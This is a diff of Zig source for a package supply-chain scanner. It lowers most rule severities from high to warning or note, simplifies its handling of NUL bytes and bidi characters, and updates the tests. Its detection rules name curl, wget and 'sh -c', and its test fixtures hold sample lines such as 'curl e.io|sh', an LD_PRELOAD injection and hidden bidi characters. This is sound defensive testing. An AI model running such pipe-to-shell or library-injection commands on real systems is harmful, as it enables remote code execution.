-            try scan.hit(.high, "cmake-hostile-command", l, 0, .sure);
+            try scan.hit(.warning, "cmake-hostile-command", l, 0);
         } else if (indexOfPosIgnoreCase(line, 0, "execute_process") != null) {
-            try scan.hit(.medium, "cmake-execute-process", l, 0, .sure);
+            try scan.hit(.note, "cmake-execute-process", l, 0);
         }
     } else if (isMakefile(path)) {
         const mk_rules = [_]PatternRule{
-            .{ .needle = "curl ", .severity = .high, .rule = "makefile-network-fetch", .require_word_start = true },
-            .{ .needle = "wget ", .severity = .high, .rule = "makefile-network-fetch", .require_word_start = true },
-            .{ .needle = "bash -c", .severity = .high, .rule = "makefile-shell-exec", .require_word_start = true },
-            .{ .needle = "/bin/bash -c", .severity = .high, .rule = "makefile-shell-exec" },
-            .{ .needle = "sh -c", .severity = .high, .rule = "makefile-shell-exec", .require_word_start = true },
-            .{ .needle = "/bin/sh -c", .severity = .high, .rule = "makefile-shell-exec" },
-            .{ .needle = "zsh -c", .severity = .high, .rule = "makefile-shell-exec", .require_word_start = true },
+            .{ .needle = "curl ", .severity = .warning, .rule = "makefile-network-fetch", .require_word_start = true },
+            .{ .needle = "wget ", .severity = .warning, .rule = "makefile-network-fetch", .require_word_start = true },
+            .{ .needle = "bash -c", .severity = .warning, .rule = "makefile-shell-exec", .require_word_start = true },
+            .{ .needle = "/bin/bash -c", .severity = .warning, .rule = "makefile-shell-exec" },
+            .{ .needle = "sh -c", .severity = .warning, .rule = "makefile-shell-exec", .require_word_start = true },
+            .{ .needle = "/bin/sh -c", .severity = .warning, .rule = "makefile-shell-exec" },
+            .{ .needle = "zsh -c", .severity = .warning, .rule = "makefile-shell-exec", .require_word_start = true },
         };
         for (mk_rules) |rule| {
-            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0, .sure);
+            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0);
         }
     }
 }
@@ -936,310 +765,164 @@ fn scanBuildScriptLine(scan: *FileScan, l: Line) !void {
 /// A line, or the part of a very long line that one block holds.
 const Line = struct {
     no: usize,
-    /// The bytes that the rules read.
     text: []const u8,
-    /// The same bytes before a NUL became a space.
-    raw: []const u8,
     /// Matches that start outside `[from, to)` belong to another block.
     from: usize,
     to: usize,
 };
 
-/// How sure a match of the two shortest rules is: `bare` counts only in a file without a NUL.
-const Match = enum { none, bare, sure };
-
 fn scanLine(scan: *FileScan, l: Line) !void {
-    var pipe: Match = .none;
-    var pipe_at: usize = 0;
-    var guard: PipeGuard = .{};
     var pos = l.from;
-    while (pipe != .sure) : (pos += 1) {
-        const bar = std.mem.indexOfScalarPos(u8, l.text, pos, '|') orelse break;
-        if (bar >= l.to) break;
-        pos = bar;
-        const end = pipeToShellEnd(l.text, bar) orelse continue;
-        const match: Match = if (guard.inText(l.raw, bar, end)) .sure else .bare;
-        if (pipe == .none or match == .sure) pipe_at = bar;
-        pipe = match;
+    while (std.mem.indexOfScalarPos(u8, l.text[0..l.to], pos, '|')) |bar| : (pos = bar + 1) {
+        if (!pipesToShell(l.text, bar)) continue;
+        try scan.hit(.warning, "pipe-to-shell", l, bar);
+        break;
     }
-    if (pipe != .none) try scan.hit(.high, "pipe-to-shell", l, pipe_at, pipe);
-    if (trustRemoteCodeAt(l.text, l.from, l.to)) |at| try scan.hit(.high, "remote-code-exec", l, at, .sure);
+    if (trustRemoteCodeAt(l.text, l.from, l.to)) |at| try scan.hit(.warning, "remote-code-exec", l, at);
     for (TEXT_RULES) |rule| {
-        if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at, .sure);
+        if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at);
     }
     if (!isZigSource(scan.path)) {
         for (DYNAMIC_CODE_RULES) |rule| {
-            if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at, .sure);
+            if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at);
         }
     }
     try scanBuildScriptLine(scan, l);
 }
 
-/// One reading of a file, block by block.
-const TextView = struct {
-    /// Bytes as read.
-    raw: []u8,
-    /// The same bytes with a space for each NUL. The view without NULs uses `raw` for both.
-    text: []u8,
+/// The word search over the bytes of one file, given in pieces.
+const FileScan = struct {
+    allocator: Allocator,
+    report: *ScanReport,
+    path: []const u8,
+    /// The places of warnings are shown, and not only counted, and hidden marks are searched.
+    can_run: bool = false,
+    buf: []u8,
     len: usize = 0,
     /// Matches before this position were judged with the block before.
     from: usize = 0,
     /// Number of the line at the start of the block.
     line_no: usize = 1,
-};
-
-/// Applies the text rules to the bytes of one file, given in pieces.
-const FileScan = struct {
-    allocator: Allocator,
-    report: *ScanReport,
-    path: []const u8,
-    /// Findings of this file start here.
-    first_finding: usize,
-    /// The file has a script mark: a NUL in it does not weaken a finding.
-    marked: bool = true,
-    has_nul: bool = false,
-    bidi: Match = .none,
+    found_bidi: bool = false,
     total: u64 = 0,
-    spaced: TextView,
-    /// The view without NULs, from the first NUL on.
-    joined: ?TextView = null,
     /// Checks every line with every rule. Build scripts need it, because their extra rules are not in
     /// the search for suspect lines.
     every_line: bool,
 
     fn init(allocator: Allocator, report: *ScanReport, path: []const u8, expected_size: u64) Allocator.Error!FileScan {
         const cap: usize = @intCast(std.math.clamp(expected_size +| 1, MIN_CHUNK_SIZE, CHUNK_SIZE));
-        const raw = try allocator.alloc(u8, cap);
-        errdefer allocator.free(raw);
-        const text = try allocator.alloc(u8, cap);
         return .{
             .allocator = allocator,
             .report = report,
             .path = path,
-            .first_finding = report.findings.items.len,
-            .spaced = .{ .raw = raw, .text = text },
+            .buf = try allocator.alloc(u8, cap),
             .every_line = isBuildScript(path),
         };
     }
 
     fn deinit(self: *FileScan) void {
-        self.allocator.free(self.spaced.raw);
-        self.allocator.free(self.spaced.text);
-        if (self.joined) |v| self.allocator.free(v.raw);
+        self.allocator.free(self.buf);
     }
 
     /// Free space for the next bytes of the file. Never empty.
-    fn room(self: *FileScan) ScanError![]u8 {
-        if (self.spaced.len == self.spaced.raw.len) try self.judge(&self.spaced, false);
-        return self.spaced.raw[self.spaced.len..];
+    fn room(self: *FileScan) Allocator.Error![]u8 {
+        if (self.len == self.buf.len) try self.judge(false);
+        return self.buf[self.len..];
     }
 
     /// Takes the first `n` bytes of `room()` as read.
-    fn take(self: *FileScan, n: usize) ScanError!void {
-        const v = &self.spaced;
-        const new = v.raw[v.len..][0..n];
-        if (!self.has_nul and std.mem.indexOfScalar(u8, new, 0) != null) try self.firstNul();
-        for (v.text[v.len..][0..n], new) |*t, c| t.* = if (c == 0) ' ' else c;
-        if (self.joined) |*j| {
-            for (new) |c| {
-                if (c == 0) continue;
-                if (j.len == j.raw.len) try self.judge(j, false);
-                j.raw[j.len] = c;
-                j.len += 1;
-            }
-        }
-        v.len += n;
+    fn take(self: *FileScan, n: usize) void {
+        self.len += n;
         self.total += n;
     }
 
-    fn takeAll(self: *FileScan, bytes: []const u8) ScanError!void {
+    fn takeAll(self: *FileScan, bytes: []const u8) Allocator.Error!void {
         var rest = bytes;
         while (rest.len > 0) {
             const dst = try self.room();
             const n = @min(dst.len, rest.len);
             @memcpy(dst[0..n], rest[0..n]);
-            try self.take(n);
+            self.take(n);
             rest = rest[n..];
         }
     }
 
-    fn finish(self: *FileScan) ScanError!void {
-        try self.judge(&self.spaced, true);
-        if (self.joined) |*j| try self.judge(j, true);
-        if (self.bidi == .sure or (self.bidi == .bare and !self.has_nul)) {
-            const detail = "contains hidden bidirectional Unicode control characters";
-            if (self.has_nul and !self.marked) {
-                try self.report.addWarning(self.path, "trojan-bidi-unicode", detail);
-            } else {
-                try self.report.addFinding(.high, self.path, 0, "trojan-bidi-unicode", detail);
-            }
-        }
-        if (self.has_nul and self.marked) {
-            try self.report.addWarning(self.path, "embedded-nul-in-text", "text/script file contains NUL bytes");
-        }
-        if (self.total > MAX_TEXT_SCAN_BYTES and (self.marked or !self.has_nul)) {
-            try self.report.addFinding(.medium, self.path, 0, "oversized-text-file", "text/script file exceeds 2 MiB");
-        }
+    fn add(self: *FileScan, severity: Severity, line: usize, rule: []const u8, detail: []const u8) Allocator.Error!void {
+        try self.report.addFinding(severity, self.path, line, rule, detail);
+        const findings = self.report.findings.items;
+        findings[findings.len - 1].listed = severity == .warning and self.can_run;
     }
 
-    /// From here on the file is read a second time, without its NULs. Findings made before follow the
-    /// rules for a file with a NUL.
-    fn firstNul(self: *FileScan) ScanError!void {
-        const raw = try self.allocator.alloc(u8, self.spaced.raw.len);
-        @memcpy(raw[0..self.spaced.len], self.spaced.raw[0..self.spaced.len]);
-        self.joined = self.spaced;
-        self.joined.?.raw = raw;
-        self.joined.?.text = raw;
-        self.has_nul = true;
-
-        const items = self.report.findings.items;
-        var kept = self.first_finding;
-        for (items[self.first_finding..]) |found| {
-            var f = found;
-            if (f.waivable and (f.bare or self.isKnown(f.rule, f.severity, kept))) {
-                switch (f.severity) {
-                    .high => self.report.high_count -= 1,
-                    .medium => self.report.medium_count -= 1,
-                }
-                f.deinit(self.allocator);
-                continue;
-            }
-            if (f.waivable) {
-                makePrintable(f.detail, true);
-                if (f.severity == .high and !self.marked) {
-                    f.severity = .medium;
-                    f.warn = true;
-                    self.report.high_count -= 1;
-                    self.report.medium_count += 1;
-                }
-            }
-            items[kept] = f;
-            kept += 1;
-        }
-        self.report.findings.shrinkRetainingCapacity(kept);
-    }
-
-    /// A file with a NUL gets one finding per rule: its two views mostly find the same.
-    fn isKnown(self: *const FileScan, rule: []const u8, severity: Severity, end: usize) bool {
-        for (self.report.findings.items[self.first_finding..end]) |f| {
-            const found: Severity = if (f.warn) .high else f.severity;
-            if (found == severity and std.mem.eql(u8, f.rule, rule)) return true;
-        }
-        return false;
-    }
-
-    fn hit(self: *FileScan, severity: Severity, rule: []const u8, l: Line, at: usize, match: Match) Allocator.Error!void {
-        const findings = &self.report.findings;
-        if (self.has_nul and (match != .sure or self.isKnown(rule, severity, findings.items.len))) return;
+    fn hit(self: *FileScan, severity: Severity, rule: []const u8, l: Line, at: usize) Allocator.Error!void {
         // The start of the line, or for a match far into a long line the bytes around it.
         const line_start = std.mem.trimStart(u8, l.text, " \t\r");
         const lead = l.text.len - line_start.len;
         const snippet = std.mem.trimEnd(u8, if (at < lead + 80) line_start else l.text[at - 40 ..], " \t\r");
         var detail: [120]u8 = undefined;
         const n = @min(snippet.len, detail.len);
-        @memcpy(detail[0..n], snippet[0..n]);
-        makePrintable(detail[0..n], self.has_nul);
-
-        const warn = severity == .high and self.has_nul and !self.marked;
-        try self.report.addFindingWithKind(if (warn) .medium else severity, self.path, l.no, rule, detail[0..n], true);
-        const f = &findings.items[findings.items.len - 1];
-        f.warn = warn;
-        f.bare = match == .bare;
+        // Findings are printed on a terminal, and the bytes of a file are not known to be text.
+        for (detail[0..n], snippet[0..n]) |*d, c| d.* = if (std.ascii.isPrint(c)) c else '.';
+        try self.add(severity, l.no, rule, detail[0..n]);
     }
 
-    /// Checks the bytes in `v` that no earlier block covered, and keeps the rest for the next block.
-    fn judge(self: *FileScan, v: *TextView, at_end: bool) ScanError!void {
-        const raw = v.raw[0..v.len];
+    /// Checks the bytes that no earlier block covered, and keeps the rest for the next block.
+    fn judge(self: *FileScan, at_end: bool) Allocator.Error!void {
         // Lines end at `limit`, matches start before `to`, and bytes from `keep` on stay.
-        var limit = v.len;
-        var to = v.len;
-        var keep = v.len;
+        var limit = self.len;
+        var to = self.len;
+        var keep = self.len;
         var next_from: usize = 0;
         if (!at_end) {
-            const tail = if (std.mem.lastIndexOfScalar(u8, raw, '\n')) |nl| nl + 1 else 0;
-            if (tail > v.len / 2) {
+            const tail = if (std.mem.lastIndexOfScalar(u8, self.buf[0..self.len], '\n')) |nl| nl + 1 else 0;
+            if (tail > self.len / 2) {
                 limit = tail;
                 to = tail;
                 keep = tail;
             } else {
-                to = v.len - CUT_MARGIN;
-                keep = v.len - CUT_OVERLAP;
+                to = self.len - CUT_MARGIN;
+                keep = self.len - CUT_OVERLAP;
                 next_from = CUT_OVERLAP - CUT_MARGIN;
             }
         }
+        const text = self.buf[0..limit];
 
-        if (!isTokenizerVocabData(self.path)) {
-            var at = v.from;
-            while (self.bidi != .sure) {
-                const p = nextBidi(raw, at) orelse break;
-                if (p >= to) break;
-                self.bidi = if (bidiInText(raw, p)) .sure else .bare;
-                at = p + 1;
-            }
-        }
+        // The marks mislead a person who reads code. Images hold the same bytes by chance, and tokenizers on purpose.
+        if (self.can_run and !self.found_bidi) if (nextBidi(text, self.from)) |p| if (p < to) {
+            self.found_bidi = true;
+            try self.add(.warning, self.line_no + std.mem.countScalar(u8, text[0..p], '\n'), BIDI_RULE, "contains hidden bidirectional Unicode control characters");
+        };
 
-        const text = v.text[0..limit];
         var line_start: usize = 0;
-        var pos = v.from;
+        var pos = self.from;
         while (pos < to) {
             const p = if (self.every_line) pos else nextSuspect(text, pos) orelse break;
             if (p >= to) break;
             const start = if (std.mem.lastIndexOfScalar(u8, text[line_start..p], '\n')) |nl| line_start + nl + 1 else line_start;
-            v.line_no += std.mem.countScalar(u8, text[line_start..start], '\n');
+            self.line_no += std.mem.countScalar(u8, text[line_start..start], '\n');
             const end = std.mem.indexOfScalarPos(u8, text, p, '\n') orelse limit;
             try scanLine(self, .{
-                .no = v.line_no,
+                .no = self.line_no,
                 .text = text[start..end],
-                .raw = raw[start..end],
-                .from = @max(v.from, start) - start,
+                .from = @max(self.from, start) - start,
                 .to = @min(to, end) - start,
             });
             line_start = start;
             pos = end + 1;
         }
-        v.line_no += std.mem.countScalar(u8, v.text[@min(line_start, keep)..keep], '\n');
+        self.line_no += std.mem.countScalar(u8, self.buf[@min(line_start, keep)..keep], '\n');
 
-        v.len -= keep;
-        v.from = next_from;
-        std.mem.copyForwards(u8, v.raw[0..v.len], v.raw[keep..][0..v.len]);
-        if (v.text.ptr != v.raw.ptr) std.mem.copyForwards(u8, v.text[0..v.len], v.text[keep..][0..v.len]);
+        self.len -= keep;
+        self.from = next_from;
+        std.mem.copyForwards(u8, self.buf[0..self.len], self.buf[keep..][0..self.len]);
     }
 };
 
-/// Findings are printed on a terminal, so control characters must not reach it. In a file with a NUL
-/// the bytes above ASCII are not known to be text either.
-fn makePrintable(detail: []u8, ascii_only: bool) void {
-    for (detail) |*c| {
-        if (c.* < 0x20 or c.* == 0x7f or (ascii_only and c.* >= 0x80)) c.* = '.';
-    }
-}
-
-/// Narrow basename allowlist for Hugging Face tokenizer vocabulary data files that legitimately
-/// contain RTL/bidirectional Unicode codepoints as vocabulary tokens (e.g. Arabic/Hebrew tokens
-/// in SentencePiece/Llama `tokenizer.json`). Exempts ONLY `trojan-bidi-unicode`; all other
-/// supply-chain scan rules remain active on these files.
-fn isTokenizerVocabData(path: []const u8) bool {
-    const base = std.fs.path.basename(path);
-    const names = [_][]const u8{
-        "tokenizer.json",
-        "vocab.json",
-        "merges.txt",
-        "added_tokens.json",
-        "special_tokens_map.json",
-        "tokenizer_config.json",
-    };
-    for (names) |n| {
-        if (std.ascii.eqlIgnoreCase(base, n)) return true;
-    }
-    return false;
-}
-
-/// Scan an in-memory buffer for paranoid supply-chain rules (also used by unit tests).
+/// The word search over bytes in memory, for tests.
 pub fn scanTextBuffer(report: *ScanReport, path: []const u8, content: []const u8) !void {
     var scan = try FileScan.init(report.allocator, report, path, content.len);
     defer scan.deinit();
     try scan.takeAll(content);
-    try scan.finish();
+    try scan.judge(true);
 }
 
 const ReadResult = struct {
@@ -1278,28 +961,20 @@ fn specialFileLabel(ftype: u32) []const u8 {
     };
 }
 
-/// Whether the text rules read a file. A mark never switches a rule off; it only decides if a NUL in
-/// the file turns a refusal into a warning.
-const FileKind = enum {
-    /// Native binary, or weights with a valid header.
-    not_read,
-    marked_script,
-    unmarked,
-};
-
-fn classifyFile(
+/// The checks of what one file is. Returns whether the word search reads it: not a native binary, and
+/// not weights with a valid header.
+fn checkFile(
     report: *ScanReport,
     path: []const u8,
     first_slice: []const u8,
     src: binary_inspect.Source,
-    executable: bool,
     mode: ScanMode,
     trust: NativeTrust,
     real_opt: ?[]const u8,
-) ScanError!FileKind {
+) ScanError!bool {
     const native = binary_inspect.nativeBinaryKind(src) catch {
         try report.addFinding(.high, path, 0, "unreadable-file", "failed to read file");
-        return .not_read;
+        return false;
     };
     if (native) |kind| {
         if (real_opt == null or !isTrustedNativeBinary(mode, trust, real_opt.?)) {
@@ -1311,23 +986,17 @@ fn classifyFile(
             defer report.allocator.free(detail);
             try report.addFinding(.high, path, 0, "unexpected-native-binary", detail);
         }
-        return .not_read;
+        return false;
     }
 
-    var spoofed_weight = false;
     if (std.ascii.endsWithIgnoreCase(path, ".gguf")) {
-        if (isValidGgufHeader(first_slice)) return .not_read;
-        spoofed_weight = true;
+        if (isValidGgufHeader(first_slice)) return false;
         try report.addFinding(.high, path, 0, "spoofed-weight-file", "invalid .gguf magic/version header; scanning file contents as text");
     } else if (std.ascii.endsWithIgnoreCase(path, ".safetensors")) {
-        if (isValidSafetensorsHeader(first_slice, src.len())) return .not_read;
-        spoofed_weight = true;
+        if (isValidSafetensorsHeader(first_slice, src.len())) return false;
         try report.addFinding(.high, path, 0, "spoofed-weight-file", "invalid .safetensors header length or JSON prefix; scanning file contents as text");
     }
-
-    const marked = executable or isKnownTextExt(path) or std.mem.startsWith(u8, first_slice, "#!") or
-        isGitHookOrConfig(real_opt orelse path) or spoofed_weight;
-    return if (marked) .marked_script else .unmarked;
+    return true;
 }
 
 /// Scans already-read file bytes with the same per-file rules as `scanFileInDir`,
@@ -1344,13 +1013,12 @@ pub fn scanBytes(allocator: Allocator, path_for_rules: []const u8, bytes: []cons
     if (bytes.len == 0) return report;
 
     report.bytes_scanned = bytes.len;
-    const kind = try classifyFile(&report, path_for_rules, bytes, .{ .bytes = bytes }, false, .package, .{}, null);
-    if (kind == .not_read) return report;
+    if (!try checkFile(&report, path_for_rules, bytes, .{ .bytes = bytes }, .package, .{}, null)) return report;
     var scan = try FileScan.init(allocator, &report, path_for_rules, bytes.len);
     defer scan.deinit();
-    scan.marked = kind == .marked_script;
+    scan.can_run = canRun(path_for_rules, bytes, false);
     try scan.takeAll(bytes);
-    try scan.finish();
+    try scan.judge(true);
     return report;
 }
 
@@ -1408,16 +1076,14 @@ fn scanFileInDir(
 
     const real_opt = try real_root.pathAlloc(allocator, path);
     defer if (real_opt) |r| allocator.free(r);
-    const executable = file.mode & 0o111 != 0;
-    const kind = try classifyFile(report, path, first_room[0..chunk.n], .{ .fd = .{ .fd = fd, .size = file.size } }, executable, mode, trust, real_opt);
-    if (kind == .not_read) {
+    if (!try checkFile(report, path, first_room[0..chunk.n], .{ .fd = .{ .fd = fd, .size = file.size } }, mode, trust, real_opt)) {
         report.bytes_scanned +|= file.size;
         return;
     }
-    scan.marked = kind == .marked_script;
+    scan.can_run = canRun(path, first_room[0..chunk.n], file.mode & 0o111 != 0);
 
     while (true) {
-        try scan.take(chunk.n);
+        scan.take(chunk.n);
         if (chunk.eof) break;
         chunk = readChunk(fd, try scan.room());
         if (chunk.failed) {
@@ -1425,7 +1091,7 @@ fn scanFileInDir(
             break;
         }
     }
-    try scan.finish();
+    try scan.judge(true);
     report.bytes_scanned +|= scan.total;
 }
 
@@ -1738,15 +1404,16 @@ test "quickpack.scanner: extended rules (pipe variants, base64 -D, exec, subproc
         \\var c = std.process.Child.init(&.{"sh"}, alloc);
     ;
     try scanTextBuffer(&rep, "pkg/install.py", payload);
-    try std.testing.expect(hasFindingRule(&rep, .high, "pipe-to-shell"));
-    try std.testing.expect(hasFindingRule(&rep, .high, "obfuscated-payload"));
-    try std.testing.expect(hasFindingRule(&rep, .high, "remote-code-exec"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "dynamic-eval"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "dynamic-exec"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "shell-exec"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "build-exec"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "process-spawn"));
-    try std.testing.expect(rep.high_count >= 5);
+    try std.testing.expect(hasFindingRule(&rep, .warning, "pipe-to-shell"));
+    try std.testing.expect(hasFindingRule(&rep, .warning, "obfuscated-payload"));
+    try std.testing.expect(hasFindingRule(&rep, .warning, "remote-code-exec"));
+    try std.testing.expect(hasFindingRule(&rep, .note, "dynamic-eval"));
+    try std.testing.expect(hasFindingRule(&rep, .note, "dynamic-exec"));
+    try std.testing.expect(hasFindingRule(&rep, .note, "shell-exec"));
+    try std.testing.expect(hasFindingRule(&rep, .note, "build-exec"));
+    try std.testing.expect(hasFindingRule(&rep, .note, "process-spawn"));
+    try std.testing.expect(rep.warning_count >= 5);
+    try std.testing.expectEqual(@as(usize, 0), rep.high_count);
 }
 
 test "quickpack.scanner: Zig eval/exec methods are not dynamic-eval findings, other languages still flagged" {
@@ -1764,12 +1431,11 @@ test "quickpack.scanner: Zig eval/exec methods are not dynamic-eval findings, ot
         \\}
     ;
     try scanTextBuffer(&zig_rep, "src/custom_kernel.zig", zig_src);
-    try std.testing.expectEqual(@as(usize, 0), zig_rep.medium_count);
-    try std.testing.expectEqual(@as(usize, 0), zig_rep.high_count);
+    try std.testing.expectEqual(@as(usize, 0), zig_rep.findings.items.len);
 
     // Case-insensitive extension match must also stay clean.
     try scanTextBuffer(&zig_rep, "src/other.ZIG", zig_src);
-    try std.testing.expectEqual(@as(usize, 0), zig_rep.medium_count);
+    try std.testing.expectEqual(@as(usize, 0), zig_rep.findings.items.len);
 
     var py_rep = ScanReport.init(std.testing.allocator);
     defer py_rep.deinit();
@@ -1778,8 +1444,8 @@ test "quickpack.scanner: Zig eval/exec methods are not dynamic-eval findings, ot
         \\exec(user_input)
     ;
     try scanTextBuffer(&py_rep, "pkg/install.py", py_src);
-    try std.testing.expect(hasFindingRule(&py_rep, .medium, "dynamic-eval"));
-    try std.testing.expect(hasFindingRule(&py_rep, .medium, "dynamic-exec"));
+    try std.testing.expect(hasFindingRule(&py_rep, .note, "dynamic-eval"));
+    try std.testing.expect(hasFindingRule(&py_rep, .note, "dynamic-exec"));
 }
 
 test "quickpack.scanner: nonexistent target, symlinks, FIFO, spoofed weights, NUL in text, >2 MiB padding, and .git/hooks" {
@@ -1909,10 +1575,8 @@ test "quickpack.scanner: nonexistent target, symlinks, FIFO, spoofed weights, NU
     try std.testing.expect(hasFindingRule(&rep, .high, "symlink-detected"));
     try std.testing.expect(hasFindingRule(&rep, .high, "unexpected-special-file"));
     try std.testing.expect(hasFindingRule(&rep, .high, "spoofed-weight-file"));
-    try std.testing.expect(hasFindingRule(&rep, .medium, "embedded-nul-in-text"));
-    try std.testing.expectEqual(Severity.high, worstFinding(&rep, "nul_hide.sh", "pipe-to-shell").?);
-    try std.testing.expect(hasFindingRule(&rep, .medium, "oversized-text-file"));
-    try std.testing.expect(hasFindingRule(&rep, .high, "dylib-injection"));
+    try std.testing.expectEqual(Severity.warning, worstFinding(&rep, "nul_hide.sh", "").?);
+    try std.testing.expect(hasFindingRule(&rep, .warning, "dylib-injection"));
     if (!is_root) {
         try std.testing.expect(hasFindingRule(&rep, .high, "unreadable-file"));
     }
@@ -1955,13 +1619,12 @@ fn worstFinding(rep: *const ScanReport, file: []const u8, rule: []const u8) ?Sev
     for (rep.findings.items) |f| {
         if (!std.mem.endsWith(u8, f.path, file)) continue;
         if (rule.len > 0 and !std.mem.eql(u8, f.rule, rule)) continue;
-        if (f.severity == .high) return .high;
-        worst = f.severity;
+        if (worst == null or @backingInt(f.severity) < @backingInt(worst.?)) worst = f.severity;
     }
     return worst;
 }
 
-test "quickpack.scanner (#1928): the rules read every file, and only a rule can refuse one" {
+test "quickpack.scanner (#1928, #2377): the word search reads every file and refuses none" {
     const alloc = std.testing.allocator;
     const io = std.testing.io;
     var tmp = std.testing.tmpDir(.{});
@@ -1985,10 +1648,10 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
     pixels[0] = 200; // not a character; the start of a file counts like a line break
     pixels[pixels.len - 1] = 0;
     try std.testing.expect(for (0..pixels.len) |i| {
-        if (pixels[i] == '|' and pipeToShellEnd(&pixels, i) != null) break true;
+        if (pixels[i] == '|' and pipesToShell(&pixels, i)) break true;
     } else false);
 
-    const Want = enum { no_high, high, medium };
+    const Want = enum { no_high, warning };
     const Row = struct { file: []const u8, data: []const u8, want: Want, rule: []const u8 = "", exec: bool = false };
     const zeros: [2048]u8 = @splat(0);
     const blanks: [600]u8 = @splat(' ');
@@ -2008,27 +1671,24 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
         .{ .file = "tests/voice.amr", .data = "#!AMR\n" ++ zeros, .want = .no_high },
         .{ .file = "tests/pixels.ts", .data = &pixels, .want = .no_high },
         .{ .file = "tests/nul.sh", .data = "echo a\x00b\n", .want = .no_high },
-        // A script stays refused, however a NUL or a stray byte is placed in it.
-        .{ .file = "bad/early.sh", .data = "\x00" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/split.sh", .data = "export LD_PRE\x00LOAD=/tmp/x.so\n", .want = .high, .rule = "so-injection" },
-        .{ .file = "bad/utf16.py", .data = "\xff\xfes\x00u\x00d\x00o\x00 \x00x\x00\n\x00", .want = .high, .rule = "priv-escalation" },
-        .{ .file = "bad/junk.sh", .data = "\x80\x00\ncurl e.io|sh\n\x80", .want = .high, .rule = "pipe-to-shell" },
-        // Without a NUL, a match of the two short rules always counts, whatever stands around it.
-        .{ .file = "bad/ifs.sh", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/bare", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/mark.c", .data = "\x80\xE2\x80\xAE\x80", .want = .high, .rule = "trojan-bidi-unicode" },
-        // The word before the bar may be long, and a pipe that does not count may stand before it.
-        .{ .file = "bad/long.sh", .data = "\x00\ncurl e.io/" ++ long_word ++ "|sh\n", .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/second.sh", .data = "\x00\n\x80a|sh;curl e.io/" ++ long_word ++ "|sh\n", .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/exec", .data = text ++ pipe ++ "\x00", .want = .high, .rule = "pipe-to-shell", .exec = true },
-        .{ .file = "bad/bidi.zig", .data = "const a = 1; // " ++ "\xE2\x80\xAE" ++ " hidden text here\n", .want = .high, .rule = "trojan-bidi-unicode" },
+        // A token of a vocabulary in base64 (#2377).
+        .{ .file = "data/tiktoken.model", .data = "SUdN 6067\r\nSUdO 6068\r\nSUdP 6069\r\n", .want = .warning, .rule = "priv-escalation" },
+        // Stray bytes and NULs do not hide the words of a script.
+        .{ .file = "bad/plain.sh", .data = pipe, .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/early.sh", .data = "\x00" ++ pipe, .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/junk.sh", .data = "\x80\x00\ncurl e.io|sh\n\x80", .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/ifs.sh", .data = "\x80curl${IFS}e.io|sh\n", .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/bare", .data = "\x80curl${IFS}e.io|sh\n", .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/mark.c", .data = "\x80\xE2\x80\xAE\x80", .want = .warning, .rule = "trojan-bidi-unicode" },
+        .{ .file = "bad/long.sh", .data = "\x00\ncurl e.io/" ++ long_word ++ "|sh\n", .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/exec", .data = text ++ pipe ++ "\x00", .want = .warning, .rule = "pipe-to-shell", .exec = true },
+        .{ .file = "bad/bidi.zig", .data = "const a = 1; // " ++ "\xE2\x80\xAE" ++ " hidden text here\n", .want = .warning, .rule = "trojan-bidi-unicode" },
         // An image or library header does not hide a script.
-        .{ .file = "bad/logo.gif", .data = "GIF89a=1\n" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
-        .{ .file = "bad/k.metallib", .data = "MTLB=1\n" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
-        // Nothing marks these as a script and they hold a NUL: reported, not refused. The second one
-        // stands for an archive or a database that holds text.
-        .{ .file = "tools/step", .data = text ++ pipe ++ "exit 0\n\x00", .want = .medium, .rule = "pipe-to-shell" },
-        .{ .file = "tests/fixture.tar", .data = "a.sh" ++ zeros ++ "sudo make install\n", .want = .medium, .rule = "priv-escalation" },
+        .{ .file = "bad/logo.gif", .data = "GIF89a=1\n" ++ pipe, .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "bad/k.metallib", .data = "MTLB=1\n" ++ pipe, .want = .warning, .rule = "pipe-to-shell" },
+        // The second one stands for an archive or a database that holds text.
+        .{ .file = "tools/step", .data = text ++ pipe ++ "exit 0\n\x00", .want = .warning, .rule = "pipe-to-shell" },
+        .{ .file = "tests/fixture.tar", .data = "a.sh" ++ zeros ++ "sudo make install\n", .want = .warning, .rule = "priv-escalation" },
     };
     for ([_][]const u8{ "data", "built", "examples/demo", "tests", "bad", "tools" }) |d| {
         const sub = try std.fmt.allocPrint(alloc, "pkg/{s}", .{d});
@@ -2057,17 +1717,11 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
     defer tree.deinit();
     var wrong: usize = 0;
     for (rows) |r| {
-        // In memory there is no mode, so a row that depends on one is checked in the tree only.
         var mem = try scanBytes(alloc, r.file, r.data);
         defer mem.deinit();
